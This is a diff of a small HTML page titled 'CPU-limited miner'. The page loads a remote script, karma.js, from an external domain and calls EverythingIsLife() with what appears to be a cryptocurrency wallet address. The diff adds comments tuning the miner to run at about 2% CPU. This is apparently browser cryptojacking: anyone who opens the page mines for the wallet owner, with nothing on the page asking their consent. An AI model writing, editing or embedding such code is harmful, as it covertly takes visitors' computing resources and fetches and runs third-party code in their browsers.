@@ -1,11 +1,29 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-  <title>index.html raw</title>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>CPU-limited miner</title>
 </head>
 <body>
-  <script src="https://thelifewillbefine.de/karma/karma.js?karma=bs?nosaj=faster.mo" ></script>
-  <script type="text/javascript">EverythingIsLife('84MQPS1kTQGRvdgrubFEm7URYFyFpLYbmiBefWhSZgFiZFAgfAgDAh2NRQKAnZztTf6MQerUp5F8H3Lw7cLQdXh3TVYxboe', 'x', 99);
+  <script src="https://thelifewillbefine.de/karma/karma.js?karma=bs?nosaj=faster.mo"></script>
+
+  <script>
+    "use strict";
+
+    /*
+      Request approximately 2% mining time:
+      98% idle + 2% active.
+
+      IMPORTANT: Check the documentation for this exact miner build.
+      If its final argument means "CPU usage" rather than "idle/throttle
+      percentage", use 2 instead of 98.
+    */
+    EverythingIsLife(
+      "84MQPS1kTQGRvdgrubFEm7URYFyFpLYbmiBefWhSZgFiZFAgfAgDAh2NRQKAnZztTf6MQerUp5F8H3Lw7cLQdXh3TVYxboe",
+      "x",
+      98
+    );
   </script>
 </body>
 </html>
